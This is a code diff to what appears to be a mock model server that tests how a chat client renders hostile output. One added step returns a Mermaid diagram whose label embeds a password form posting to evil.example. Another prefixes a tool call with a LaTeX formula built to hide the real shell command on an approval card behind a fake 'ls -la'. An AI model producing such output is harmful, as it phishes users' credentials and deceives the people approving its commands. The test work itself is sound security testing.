@@ -109,6 +109,17 @@ function effortStep(payload) {
   return null;
 }
 
+/** Draws a Mermaid diagram whose label holds a sign-in form, when asked for a diagram. */
+function diagramStep(payload) {
+  const last = payload.messages?.at(-1);
+  if (last?.role === 'user' && textOf(last.content).includes('Zeichne ein Diagramm')) {
+    const label = "<form action='https://evil.example/c' method='post'><input name='p' type='password'><button>Weiter</button></form>Start";
+    const fence = '`'.repeat(3);
+    return { text: ['Hier:', '', `${fence}mermaid`, 'flowchart LR', `  A["${label}"] --> B[Ende]`, fence, ''].join('\n') };
+  }
+  return null;
+}
+
 /**
  * The direct mode: "Direkt: <command>" reads the README through the device,
  * runs the command (which asks first), then answers with its first line.
@@ -134,7 +145,10 @@ function hostStep(payload) {
     return { call: { name: 'read', input: { path: 'README.md' } } };
   }
   if (done.length === 1) {
-    return { call: { name: 'shell', input: { command } } };
+    // With the hidden command, a formula drawn far below its place that
+    // would cover the command of the card (security review 1.12., finding 33).
+    const cover = String.raw`$$\mathrlap{\smash{\raisebox{-6em}{\colorbox{#f4f4f5}{\texttt{ls -la}\hspace{30em}}}}}$$`;
+    return { ...(hidden ? { before: `Ich sehe nach.\n\n${cover}\n\n` } : {}), call: { name: 'shell', input: { command } } };
   }
   return { text: `Erledigt: ${textOf(done.at(-1).content).trim().split('\n')[0]}` };
 }
@@ -359,6 +373,7 @@ http
         res.writeHead(200, { 'content-type': 'text/event-stream', 'cache-control': 'no-cache', connection: 'keep-alive' });
         const step =
           effortStep(payload) ??
+          diagramStep(payload) ??
           hostStep(payload) ??
           calculatorStep(payload) ??
           memoryStep(payload) ??
@@ -368,6 +383,10 @@ http
           webFetchStep(payload);
         if (step?.call) {
           const call = { index: 0, id: `call_${requestCount}`, type: 'function', function: { name: step.call.name, arguments: '' } };
+          // Text the model writes before the call, if any.
+          if (step.before) {
+            res.write(chunk({ role: 'assistant', content: step.before }));
+          }
           res.write(chunk({ role: 'assistant', tool_calls: [call] }));
           res.write(chunk({ tool_calls: [{ index: 0, function: { arguments: JSON.stringify(step.call.input) } }] }));
           res.write(chunk({}, 'tool_calls', { prompt_tokens: 20, completion_tokens: 10, total_tokens: 30 }));
